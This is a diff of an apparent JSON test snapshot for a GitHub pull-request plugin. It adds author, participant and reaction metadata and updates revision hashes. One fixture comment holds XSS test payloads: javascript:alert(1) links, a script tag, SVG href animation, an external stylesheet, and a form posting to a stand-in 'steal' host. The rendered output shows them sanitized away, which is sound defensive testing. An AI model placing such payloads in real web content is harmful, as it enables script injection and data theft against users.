@@ -124,7 +124,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": true,
-      "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+      "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -140,7 +140,7 @@
       "size_route": "/api/plugin/github/pull-size?number=7&left=f92fd713acd521d4ebb62fb9f345ec927b8b6d1b&right=85fcb2fa9e77eb5db485ffef445cbbc645d6db4a&store=<STORE>",
       "record": {
         "schema_version": 3,
-        "projection_version": 2,
+        "projection_version": 3,
         "source": "https://github.com/octo/demo",
         "number": 7,
         "fetched_at": "2026-09-17T12:00:00Z",
@@ -172,6 +172,27 @@
           ],
           "author": "forker",
           "author_avatar_url": null,
+          "author_association": "none",
+          "author_is_bot": false,
+          "assignees": [],
+          "requested_reviewers": [],
+          "requested_teams": [],
+          "milestone": null,
+          "locked": false,
+          "active_lock_reason": null,
+          "reactions": [],
+          "participants": [
+            {
+              "login": "forker",
+              "avatar_url": null,
+              "is_bot": false
+            },
+            {
+              "login": "maintainer",
+              "avatar_url": null,
+              "is_bot": false
+            }
+          ],
           "created_at": "2026-09-16T10:57:23Z",
           "updated_at": "2026-09-16T17:39:01Z",
           "merged_at": null,
@@ -193,8 +214,12 @@
             "id": 3341937855,
             "author": "maintainer",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "Thanks. CI is green; one question inline.",
             "body_truncated": false,
+            "reactions": [],
+            "html_url": null,
             "created_at": "2026-09-16T17:34:17Z",
             "updated_at": "2026-09-16T17:35:33Z"
           }
@@ -205,8 +230,11 @@
             "state": "COMMENTED",
             "author": "maintainer",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "",
             "body_truncated": false,
+            "html_url": null,
             "submitted_at": "2026-09-16T12:32:50Z",
             "commit_id": "f7c5a9918657080d6aeb455902615b6e17df760a"
           },
@@ -215,8 +243,11 @@
             "state": "APPROVED",
             "author": "maintainer",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "Looks right.",
             "body_truncated": false,
+            "html_url": null,
             "submitted_at": "2026-09-16T17:36:02Z",
             "commit_id": "85fcb2fa9e77eb5db485ffef445cbbc645d6db4a"
           }
@@ -238,8 +269,12 @@
             "diff_hunk_truncated": false,
             "author": "maintainer",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "Why does this line change?",
             "body_truncated": false,
+            "reactions": [],
+            "html_url": null,
             "created_at": "2026-09-16T12:32:50Z",
             "updated_at": "2026-09-16T12:32:50Z"
           },
@@ -259,8 +294,12 @@
             "diff_hunk_truncated": false,
             "author": "forker",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "It no longer does; the second line is new.",
             "body_truncated": false,
+            "reactions": [],
+            "html_url": null,
             "created_at": "2026-09-16T17:30:11Z",
             "updated_at": "2026-09-16T17:30:11Z"
           }
@@ -404,7 +443,7 @@
     "body": {
       "number": 7,
       "fetched_at": "2026-09-17T12:00:00Z",
-      "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+      "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
       "part": "body",
       "html": "\n<div><div><p>The app counts to one.</p>\n<p>This teaches it <strong>two</strong>.</p></div></div>"
     }
@@ -415,7 +454,7 @@
     "body": {
       "number": 7,
       "fetched_at": "2026-09-17T12:00:00Z",
-      "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+      "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
       "part": "issue_comment/3341937855",
       "html": "\n<div><div><p>Thanks. CI is green; one question inline.</p></div></div>"
     }
@@ -426,7 +465,7 @@
     "body": {
       "number": 7,
       "fetched_at": "2026-09-17T12:00:00Z",
-      "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+      "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
       "part": "review/3279967139",
       "html": "\n<div><div><p>Looks right.</p></div></div>"
     }
@@ -437,7 +476,7 @@
     "body": {
       "number": 7,
       "fetched_at": "2026-09-17T12:00:00Z",
-      "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+      "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
       "part": "review_comment/2383608906",
       "html": "\n<div><div><p>Why does this line change?</p></div></div>"
     }
@@ -488,7 +527,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": true,
-      "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+      "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -543,7 +582,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": true,
-      "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+      "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -600,7 +639,7 @@
         "head_moved": false,
         "changed": false,
         "checks_pending": true,
-        "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+        "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
         "fresh_for_s": 60.0,
         "probe_every_s": 5.0,
         "refreshing": true,
@@ -657,7 +696,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": true,
-      "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+      "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": true,
@@ -712,7 +751,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": true,
-      "record_revision": "a9dfa5c72aff60d11d992707bfdd715db78cd3ffae4b076b64dc271ddaefb538",
+      "record_revision": "dade9f3faf6b6e041c070b8754f348a1c088df0b1dc467c3761acc88c9fc5e98",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -771,7 +810,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": true,
-      "record_revision": "d415e0662857f8412fe6c1fb46a6134711a2acf91a68be14be86901e6130510f",
+      "record_revision": "a023e600d4df4befccade2813d14ed7247cd435bc2d0b8d3b339c0c0d21636d1",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -787,7 +826,7 @@
       "size_route": "/api/plugin/github/pull-size?number=7&left=f92fd713acd521d4ebb62fb9f345ec927b8b6d1b&right=85fcb2fa9e77eb5db485ffef445cbbc645d6db4a&store=<STORE>",
       "record": {
         "schema_version": 3,
-        "projection_version": 2,
+        "projection_version": 3,
         "source": "https://github.com/octo/demo",
         "number": 7,
         "fetched_at": "2026-09-17T12:06:00Z",
@@ -819,6 +858,27 @@
           ],
           "author": "forker",
           "author_avatar_url": null,
+          "author_association": "none",
+          "author_is_bot": false,
+          "assignees": [],
+          "requested_reviewers": [],
+          "requested_teams": [],
+          "milestone": null,
+          "locked": false,
+          "active_lock_reason": null,
+          "reactions": [],
+          "participants": [
+            {
+              "login": "forker",
+              "avatar_url": null,
+              "is_bot": false
+            },
+            {
+              "login": "maintainer",
+              "avatar_url": null,
+              "is_bot": false
+            }
+          ],
           "created_at": "2026-09-16T10:57:23Z",
           "updated_at": "2026-09-16T17:39:01Z",
           "merged_at": null,
@@ -840,8 +900,12 @@
             "id": 3341937855,
             "author": "maintainer",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "Thanks. CI is green; one question inline.",
             "body_truncated": false,
+            "reactions": [],
+            "html_url": null,
             "created_at": "2026-09-16T17:34:17Z",
             "updated_at": "2026-09-16T17:35:33Z"
           },
@@ -849,8 +913,12 @@
             "id": 3341937856,
             "author": "forker",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "Rebased on `topic`; see [the docs](docs/new.md).\n\n<link rel=\"stylesheet\" href=\"http://127.0.0.1:9/evil.css\"><style>p{color:red}</style>\n<img src=\"https://example.com/badge.png\" alt=\"build badge\"> <img src=\"javascript:alert(1)\">\n<a id=\"metabrowser\" name=\"settings\" href=\"https://example.com/x\" ping=\"https://e.x/p\" attributionsrc=\"https://e.x/a\">x</a>\n<svg width=\"10\" height=\"10\"><rect width=\"10\" height=\"10\" fill=\"url(http://e.x/f#p)\" stroke=\"url(http://e.x/s#p)\" marker-start=\"url(http://e.x/m#p)\" filter=\"url(http://e.x/fi#p)\" mask=\"url(http://e.x/ma#p)\" clip-path=\"url(http://e.x/c#p)\"/><use href=\"#kpress-icon-copy\"></use><a href=\"#x\"><set attributeName=\"href\" to=\"javascript:alert(1)\"/><animate attributeName=\"href\" values=\"javascript:alert(1)\"/>s</a></svg>\n<div data-kpress-video-id=\"dQw4w9WgXcQ\">video</div><span data-mb-copy=\"evil\" data-nav-dir=\"up\">copy</span><div class=\"modal-overlay\">fake dialog</div><p style=\"cursor:url(http://e.x/c.png),auto\">styled</p>\n<form action=\"https://e.x/steal\"><input name=\"q\" src=\"https://e.x/i.png\"></form><iframe src=\"https://e.x/f\"></iframe><video src=\"https://e.x/v.mp4\"></video><script>alert(1)</script>\n",
             "body_truncated": false,
+            "reactions": [],
+            "html_url": null,
             "created_at": "2026-09-17T12:03:00Z",
             "updated_at": "2026-09-17T12:03:00Z"
           }
@@ -861,8 +929,11 @@
             "state": "COMMENTED",
             "author": "maintainer",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "",
             "body_truncated": false,
+            "html_url": null,
             "submitted_at": "2026-09-16T12:32:50Z",
             "commit_id": "f7c5a9918657080d6aeb455902615b6e17df760a"
           },
@@ -871,8 +942,11 @@
             "state": "APPROVED",
             "author": "maintainer",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "Looks right.",
             "body_truncated": false,
+            "html_url": null,
             "submitted_at": "2026-09-16T17:36:02Z",
             "commit_id": "85fcb2fa9e77eb5db485ffef445cbbc645d6db4a"
           }
@@ -894,8 +968,12 @@
             "diff_hunk_truncated": false,
             "author": "maintainer",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "Why does this line change?",
             "body_truncated": false,
+            "reactions": [],
+            "html_url": null,
             "created_at": "2026-09-16T12:32:50Z",
             "updated_at": "2026-09-16T12:32:50Z"
           },
@@ -915,8 +993,12 @@
             "diff_hunk_truncated": false,
             "author": "forker",
             "author_avatar_url": null,
+            "author_association": "none",
+            "author_is_bot": false,
             "body": "It no longer does; the second line is new.",
             "body_truncated": false,
+            "reactions": [],
+            "html_url": null,
             "created_at": "2026-09-16T17:30:11Z",
             "updated_at": "2026-09-16T17:30:11Z"
           }
@@ -966,7 +1048,7 @@
     "body": {
       "number": 7,
       "fetched_at": "2026-09-17T12:06:00Z",
-      "record_revision": "d415e0662857f8412fe6c1fb46a6134711a2acf91a68be14be86901e6130510f",
+      "record_revision": "a023e600d4df4befccade2813d14ed7247cd435bc2d0b8d3b339c0c0d21636d1",
       "part": "issue_comment/3341937856",
       "html": "\n<div><div><p>Rebased on <code>topic</code>; see <a href=\"https://github.com/octo/demo/pull/docs/new.md\" target=\"_blank\" rel=\"noopener noreferrer\" data-metabrowser-path-relative=\"\">the docs</a>.</p>\n\n<img loading=\"lazy\" referrerpolicy=\"no-referrer\" src=\"https://example.com/badge.png\" alt=\"build badge\"> <span class=\"mb-image-fallback\">image</span>\n<a href=\"https://example.com/x\" target=\"_blank\" rel=\"noopener noreferrer\">x</a>\n\n<div>video</div><span>copy</span><div>fake dialog</div><p>styled</p></div></div>"
     }
@@ -989,7 +1071,7 @@
         "head_moved": false,
         "changed": false,
         "checks_pending": true,
-        "record_revision": "d415e0662857f8412fe6c1fb46a6134711a2acf91a68be14be86901e6130510f",
+        "record_revision": "a023e600d4df4befccade2813d14ed7247cd435bc2d0b8d3b339c0c0d21636d1",
         "fresh_for_s": 60.0,
         "probe_every_s": 5.0,
         "refreshing": false,
@@ -1047,7 +1129,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": true,
-      "record_revision": "d415e0662857f8412fe6c1fb46a6134711a2acf91a68be14be86901e6130510f",
+      "record_revision": "a023e600d4df4befccade2813d14ed7247cd435bc2d0b8d3b339c0c0d21636d1",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -1105,7 +1187,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": false,
-      "record_revision": "1fefe2d79d1485b1e1199b5f8c104d9296ee0ec326352bb1bedee5139d1897e7",
+      "record_revision": "5ca4476399632085b506f1ff0af9679e8ae7453e360004547098e7bc5793080e",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -1121,7 +1203,7 @@
       "size_route": "/api/plugin/github/pull-size?number=8&left=f92fd713acd521d4ebb62fb9f345ec927b8b6d1b&right=8ae27617c9c475851b67ee69433d008836d112ba&store=<STORE>",
       "record": {
         "schema_version": 3,
-        "projection_version": 2,
+        "projection_version": 3,
         "source": "https://github.com/octo/demo",
         "number": 8,
         "fetched_at": "2026-09-17T12:06:00Z",
@@ -1147,6 +1229,22 @@
           "labels": [],
           "author": "maintainer",
           "author_avatar_url": null,
+          "author_association": "none",
+          "author_is_bot": false,
+          "assignees": [],
+          "requested_reviewers": [],
+          "requested_teams": [],
+          "milestone": null,
+          "locked": false,
+          "active_lock_reason": null,
+          "reactions": [],
+          "participants": [
+            {
+              "login": "maintainer",
+              "avatar_url": null,
+              "is_bot": false
+            }
+          ],
           "created_at": "2026-09-16T10:57:23Z",
           "updated_at": "2026-09-16T17:39:01Z",
           "merged_at": "2026-09-16T18:00:00Z",
@@ -1276,7 +1374,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": false,
-      "record_revision": "5c011c3a5b821c19776edbdfa483a6ec9360c8295d279a5527cd55fbe14b7766",
+      "record_revision": "d629412e966c3d4e4d4b881444718de79bd1d426202afdc0a0ab99635285e49a",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -1292,7 +1390,7 @@
       "size_route": "/api/plugin/github/pull-size?number=9&left=f92fd713acd521d4ebb62fb9f345ec927b8b6d1b&right=0fe10aeb84bee6fe05150d6d9f6da3f4d68549bd&store=<STORE>",
       "record": {
         "schema_version": 3,
-        "projection_version": 2,
+        "projection_version": 3,
         "source": "https://github.com/octo/demo",
         "number": 9,
         "fetched_at": "2026-09-17T12:06:00Z",
@@ -1324,6 +1422,16 @@
           ],
           "author": null,
           "author_avatar_url": null,
+          "author_association": "none",
+          "author_is_bot": false,
+          "assignees": [],
+          "requested_reviewers": [],
+          "requested_teams": [],
+          "milestone": null,
+          "locked": false,
+          "active_lock_reason": null,
+          "reactions": [],
+          "participants": [],
           "created_at": "2026-09-16T10:57:23Z",
           "updated_at": "2026-09-16T17:39:01Z",
           "merged_at": null,
@@ -1418,7 +1526,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": false,
-      "record_revision": "be661cdd190c7d2665ed14d96f20d2059d0ff58522a15e34924d7ba4d2271701",
+      "record_revision": "7698a2ec189685483f350a0e4ff81ecf348ac702867b89588d52dcbfb201a644",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -1473,7 +1581,7 @@
       "head_moved": false,
       "changed": false,
       "checks_pending": false,
-      "record_revision": "be661cdd190c7d2665ed14d96f20d2059d0ff58522a15e34924d7ba4d2271701",
+      "record_revision": "7698a2ec189685483f350a0e4ff81ecf348ac702867b89588d52dcbfb201a644",
       "fresh_for_s": 60.0,
       "probe_every_s": 5.0,
       "refreshing": false,
@@ -1530,7 +1638,7 @@
         "head_moved": false,
         "changed": false,
         "checks_pending": false,
-        "record_revision": "be661cdd190c7d2665ed14d96f20d2059d0ff58522a15e34924d7ba4d2271701",
+        "record_revision": "7698a2ec189685483f350a0e4ff81ecf348ac702867b89588d52dcbfb201a644",
         "fresh_for_s": 60.0,
         "probe_every_s": 5.0,
         "refreshing": false,
@@ -1589,7 +1697,7 @@
         "head_moved": false,
         "changed": false,
         "checks_pending": false,
-        "record_revision": "be661cdd190c7d2665ed14d96f20d2059d0ff58522a15e34924d7ba4d2271701",
+        "record_revision": "7698a2ec189685483f350a0e4ff81ecf348ac702867b89588d52dcbfb201a644",
         "fresh_for_s": 60.0,
         "probe_every_s": 5.0,
         "refreshing": true,
